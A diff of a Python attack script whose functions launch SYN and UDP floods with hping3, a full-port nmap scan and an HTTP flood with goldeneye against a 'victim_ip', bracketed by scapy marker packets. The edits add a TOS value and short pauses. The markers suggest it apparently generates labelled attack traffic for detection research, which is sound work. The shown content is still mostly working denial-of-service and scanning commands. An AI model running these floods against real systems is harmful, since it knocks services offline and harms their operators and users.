@@ -4,7 +4,7 @@ from os import system
 from time import sleep
 
 def send_marker(marker_type, victim_ip):
-    marker_packet = IP(dst=victim_ip)/TCP(
+    marker_packet = IP(dst=victim_ip, tos=0x10)/TCP(
         dport=9999,  # Special port for markers
         flags="E",  # Flags ECN-Echo (not common)
         seq=0x4D41524B if marker_type == "start" else 0x454E444D  # "MARK" o "ENDM" en hex
@@ -18,6 +18,7 @@ def syn_flood(victim_ip, duration):
     system(f"hping3 -S -p 80 --flood {victim_ip} &")
     sleep(duration)
     system("pkill hping3")
+    sleep(2)
     send_marker("end", victim_ip)
     end_time = datetime.now(timezone.utc).isoformat()
     print("Attack complete")
@@ -30,6 +31,7 @@ def udp_flood(victim_ip, duration):
     system(f"hping3 --udp -p 53 --flood {victim_ip} &")
     sleep(duration)
     system("pkill hping3")
+    sleep(2)
     send_marker("end", victim_ip)
     end_time = datetime.now(timezone.utc).isoformat()
     print("Attack complete")
@@ -43,6 +45,7 @@ def port_scan(victim_ip, duration):
     while datetime.now(timezone.utc) < end_time_target:
         system(f"nmap -p 1-65535 {victim_ip} -Pn --max-retries 0")
         system("pkill nmap")
+    sleep(2)
     send_marker("end", victim_ip)
     end_time = datetime.now(timezone.utc).isoformat()
     print("Attack complete")
@@ -55,6 +58,7 @@ def data_volume(victim_ip, duration):
     system(f"goldeneye http://{victim_ip} -w 5 -s 5 &")
     sleep(duration)
     system("pkill goldeneye")
+    sleep(2)
     send_marker("end", victim_ip)
     end_time = datetime.now(timezone.utc).isoformat()
     print("Attack complete")
